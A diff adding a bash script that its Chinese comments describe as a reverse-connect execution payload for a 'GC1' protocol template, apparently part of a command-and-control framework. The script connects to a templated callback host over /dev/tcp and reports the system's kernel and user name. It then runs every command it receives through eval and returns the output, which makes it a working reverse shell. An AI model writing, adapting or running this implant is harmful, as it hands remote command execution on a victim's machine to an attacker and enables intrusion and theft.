@@ -1,0 +1,15 @@
+#!/usr/bin/env bash
+# 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+# bash 方言执行件：/dev/tcp 回连 + 长度前缀帧回读。空转 300 秒自退。
+exec 3<>/dev/tcp/{callback_host}/{callback_port} || exit 1
+printf 'GC1 %s %s\n' '{token}' "$(uname -sr)@$(id -un 2>/dev/null)" >&3
+while IFS= read -r -t 300 gc_cmd <&3; do
+  gc_cmd="$(printf '%s' "$gc_cmd" | sed 's/\r$//')"
+  [ -z "$gc_cmd" ] && continue
+  gc_out="$(eval "$gc_cmd" 2>&1 | head -c 65536)"
+  gc_rc="${PIPESTATUS[0]}"
+  gc_len="$(printf '%s' "$gc_out" | wc -c)"
+  printf 'GC2 %d %d\n' "$gc_rc" "$gc_len" >&3
+  printf '%s' "$gc_out" >&3
+done
+exec 3<&- 3>&-
